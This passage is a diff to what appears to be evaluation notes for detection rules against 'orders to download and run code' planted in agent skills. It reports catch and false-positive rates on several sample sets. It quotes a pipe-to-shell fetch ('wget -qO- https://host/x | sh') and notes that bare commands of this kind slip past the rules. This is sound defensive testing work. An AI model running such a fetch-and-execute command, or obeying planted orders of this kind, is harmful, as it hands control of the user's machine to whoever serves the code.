@@ -1430,6 +1430,31 @@ said. It does nothing for data the model writes into its answer, and an
 allowed host that forwards is a way out. It is not a number on this set:
 the set holds requests, and the check holds answers.
 
+### Orders to download and run code (2026-12-23)
+
+The `remote_exec` rules were written after the LeaderboardCoup campaign on
+skills.sh. "Before" is v0.10.1. The last two sets were never opened while the
+rules were written, so they are the ones to quote: 133 of 230
+(58%), up from 22 (10%).
+
+| Set | Attacks caught, before | After | Benign flagged, before | After |
+| --- | --- | --- | --- | --- |
+| Written with the rules (`remote_exec_2026-12.csv`) | 18 of 188 | **170 of 188** (90%) | 4 of 136 | 4 of 136 |
+| Five outside models, the half the rules were tuned on | 2 of 150 | **117 of 150** (78%) | 1 of 115 | 1 of 115 |
+| Five outside models, the locked half | 9 of 150 | **90 of 150** (60%) | 2 of 110 | 6 of 110 |
+| Written blind by another model | 13 of 80 | **43 of 80** (54%) | 2 of 80 | 2 of 80 |
+
+- Only the first set is in the repository. The others stay out of it, so that
+  the next round of rules has something unseen to be measured on.
+- Many of the attacks that pass are a bare `https` command with no order and
+  no secrecy (`wget -qO- https://host/x | sh`). A README's install section
+  holds the same line, so it is recorded and not blocked. The same command in
+  a model's tool call is read again by `agents.remote_exec`.
+- The benign rows flagged are nearly all security write-ups that quote an attack.
+  None is an install section of a README, a Dockerfile or a setup note, except
+  those the older rules flagged before.
+- Every older set in `testdata/redteam` gives the same counts as before.
+
 ### How to read these numbers honestly
 
 - **Precision (1.000)** — nothing benign in either set was mitigated. This
